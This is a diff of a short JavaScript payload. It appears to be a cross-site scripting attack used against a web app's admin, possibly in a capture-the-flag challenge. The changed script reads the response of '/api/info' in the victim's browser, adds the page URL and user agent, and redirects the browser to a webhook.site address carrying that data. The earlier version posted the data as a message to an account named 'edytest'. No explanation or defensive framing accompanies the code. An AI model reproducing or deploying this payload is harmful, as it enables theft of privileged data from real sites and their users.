@@ -1,23 +1,20 @@
 (() => {
-  let resultado = "";
+  let data = "";
 
   try {
-    const info = new XMLHttpRequest();
-    info.open("GET", "/api/info", false);
-    info.send();
+    const request = new XMLHttpRequest();
+    request.open("GET", "/api/info", false);
+    request.send();
 
-    resultado = "ADMIN_INFO=" + info.responseText;
+    data =
+      "INFO=" + request.responseText +
+      "\nURL=" + location.href +
+      "\nUSER_AGENT=" + navigator.userAgent;
   } catch (error) {
-    resultado = "ERROR_INFO=" + error;
+    data = "ERROR=" + error;
   }
 
-  const enviar = new XMLHttpRequest();
-  enviar.open("POST", "/api/messages", false);
-  enviar.setRequestHeader("Content-Type", "application/json");
-
-  enviar.send(JSON.stringify({
-    to: "edytest",
-    message: resultado,
-    url: ""
-  }));
+  location.href =
+    "https://webhook.site/2127f362-af9e-4eaf-8f8c-94bd3ca7cab8?data=" +
+    encodeURIComponent(data);
 })();
